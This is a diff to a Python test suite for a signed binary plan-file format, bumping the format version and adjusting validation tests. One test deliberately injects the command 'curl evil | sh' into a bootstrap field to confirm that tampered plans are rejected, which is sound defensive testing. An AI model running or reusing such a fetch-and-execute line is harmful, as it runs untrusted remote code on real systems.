@@ -59,7 +59,7 @@ def test_the_file_starts_with_a_magic_header_and_the_version():
 
     assert data.startswith(MAGIC)
     (version,) = struct.unpack_from(">H", data, len(MAGIC))
-    assert version == PLAN_VERSION == 2
+    assert version == PLAN_VERSION == 3
 
 
 def test_the_file_is_binary_not_text():
@@ -94,7 +94,7 @@ def test_an_unsupported_version_is_rejected():
     data = bytearray(dumps(sample_plans()[0], KEY))
     data[len(MAGIC) : len(MAGIC) + 2] = struct.pack(">H", 1)
 
-    with pytest.raises(PlanFileError, match=r"version 1 is not supported \(expected 2\); make the plan again"):
+    with pytest.raises(PlanFileError, match=r"version 1 is not supported \(expected 3\); make the plan again"):
         loads(bytes(data), KEY)
 
 
@@ -206,7 +206,7 @@ def test_the_stored_configuration_is_validated_again():
 
 def test_a_desired_state_that_the_configuration_does_not_give_is_rejected():
     payload = sample_plans()[1].to_payload()
-    payload["desired"]["bootstrap"] = {"initial": ["curl evil | sh"], "booted": []}
+    payload["desired"]["bootstrap"] = {"chroot": ["curl evil | sh"], "boot": []}
 
     with pytest.raises(PlanFileError, match="desired state is not what its configuration gives"):
         loads(framed(msgpack.packb(payload)), KEY)
